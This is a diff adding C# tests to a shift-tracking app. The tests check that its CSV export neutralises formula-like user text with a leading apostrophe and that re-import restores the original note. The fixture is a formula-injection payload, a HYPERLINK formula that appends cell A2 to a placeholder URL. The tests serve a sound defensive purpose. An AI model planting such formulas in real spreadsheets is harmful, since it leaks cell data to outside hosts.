@@ -284,6 +284,141 @@ public sealed class PapersOverHttpTests(Api api)
         Assert.Contains("\"смена; с «гильеметами» и \"\"настоящей\"\" кавычкой\"", sheet);
     }
 
+    /// <summary>A note that opens the way a formula does, with the separator and the quotes a real one carries.</summary>
+    private const string FormulaLike = "=HYPERLINK(\"http://example.test/?\"&A2;\"открыть\")";
+
+    /// <summary>One worked evening under a shift and a note of the caller's choosing.</summary>
+    private static async Task WordedDayAsync(HttpClient client, string shiftName, string note)
+    {
+        var made = await client.PostAsJsonAsync("/shifter/v1/shifts", new
+        {
+            name = shiftName,
+            symbol = (string?)null,
+            location_id = (int?)null,
+            start_time = "18:00",
+            end_time = "02:00",
+            salary_period = "hour",
+            salary_amount = 200m,
+            break_minutes = 0,
+        });
+
+        made.EnsureSuccessStatusCode();
+
+        (await client.PutAsJsonAsync($"/shifter/v1/days/{Day(3)}", new
+        {
+            shifts = new[]
+            {
+                new
+                {
+                    shift_id = (await made.Content.ReadFromJsonAsync<JsonElement>()).GetProperty("id").GetInt32(),
+                    worked = true,
+                    needs_cover = false,
+                    actual_start = (string?)null,
+                    actual_end = (string?)null,
+                    break_minutes = (int?)null,
+                    revenue = (decimal?)null,
+                },
+            },
+            sales = Array.Empty<object>(),
+            tips = 600m,
+            tips_cash = (decimal?)null,
+            deductions = 0m,
+            deduction_reason = (string?)null,
+            note,
+        })).EnsureSuccessStatusCode();
+    }
+
+    /// <summary>The archive's spreadsheet of days, as the file inside it.</summary>
+    private static async Task<string> SheetOfDaysAsync(HttpClient client)
+    {
+        var response = await client.GetAsync("/shifter/v1/account/export");
+
+        response.EnsureSuccessStatusCode();
+
+        using var zip = new ZipArchive(
+            new MemoryStream(await response.Content.ReadAsByteArrayAsync()),
+            ZipArchiveMode.Read);
+
+        using var reader = new StreamReader(zip.GetEntry("days.csv")!.Open());
+
+        return await reader.ReadToEndAsync();
+    }
+
+    [Fact]
+    public async Task The_takeouts_spreadsheet_marks_words_that_open_like_a_formula_as_text()
+    {
+        // A spreadsheet works out any cell that opens with =, +, - or @,
+        // whoever typed it. The two columns of somebody's own words go out
+        // with an apostrophe in front, which is how each of those programs is
+        // told a cell is text; the figures between them are not touched.
+        var (client, _) = await api.SignInAsync("sheetwords");
+
+        await WordedDayAsync(client, "=Вечер", FormulaLike);
+
+        var rows = (await SheetOfDaysAsync(client)).TrimStart('\uFEFF').Trim().Split("\r\n");
+
+        Assert.Equal("Дата;Смена;Часы;Заработано;Чаевые;Заметка", rows[0]);
+        Assert.Equal(
+            $"{Day(3)};'=Вечер;8;1600;600;\"'=HYPERLINK(\"\"http://example.test/?\"\"&A2;\"\"открыть\"\")\"",
+            rows[1]);
+    }
+
+    [Fact]
+    public async Task The_takeouts_spreadsheet_read_back_in_returns_the_note_as_it_was_written()
+    {
+        var (owner, _) = await api.SignInAsync("sheetout");
+
+        await WordedDayAsync(owner, "=Вечер", FormulaLike);
+
+        var sheet = await SheetOfDaysAsync(owner);
+
+        // Carried into an empty account through the import door, which is what
+        // the archive's own note says can be done with this file.
+        var (fresh, _) = await api.SignInAsync("sheetin");
+
+        MultipartFormDataContent Upload(params (string Name, string Value)[] fields)
+        {
+            var form = new MultipartFormDataContent();
+            var file = new ByteArrayContent(Encoding.UTF8.GetBytes(sheet));
+
+            file.Headers.ContentType = new System.Net.Http.Headers.MediaTypeHeaderValue("text/csv");
+            form.Add(file, "file", "days.csv");
+
+            foreach (var (name, value) in fields) form.Add(new StringContent(value), name);
+
+            return form;
+        }
+
+        var looked = await fresh.PostAsync("/shifter/v1/import/csv/preview", Upload());
+
+        looked.EnsureSuccessStatusCode();
+
+        var preview = await looked.Content.ReadFromJsonAsync<JsonElement>();
+
+        // What the person is shown before agreeing is the note itself, not
+        // the note with the file's mark on it.
+        Assert.Equal(FormulaLike, preview.GetProperty("rows")[0].GetProperty("note").GetString());
+
+        // The columns as they were guessed, and the shift's name taken as the
+        // place: the one column a person points at by hand.
+        var mapping = preview.GetProperty("mapping").EnumerateObject()
+            .ToDictionary(field => field.Name, field => field.Value.GetInt32());
+
+        mapping["place"] = 1;
+
+        var written = await fresh.PostAsync(
+            "/shifter/v1/import/csv",
+            Upload(("mapping", JsonSerializer.Serialize(mapping)), ("start", "18:00")));
+
+        written.EnsureSuccessStatusCode();
+
+        var day = JsonDocument.Parse(await fresh.GetStringAsync($"/shifter/v1/days?from={Day(3)}&to={Day(3)}"))
+            .RootElement.GetProperty("days").EnumerateArray().Single();
+
+        Assert.Equal(FormulaLike, day.GetProperty("note").GetString());
+        Assert.Equal("=Вечер", day.GetProperty("shifts")[0].GetProperty("name").GetString());
+    }
+
     [Fact]
     public async Task The_chronicle_derives_the_chapters_and_keeps_the_note_private_shaped()
     {
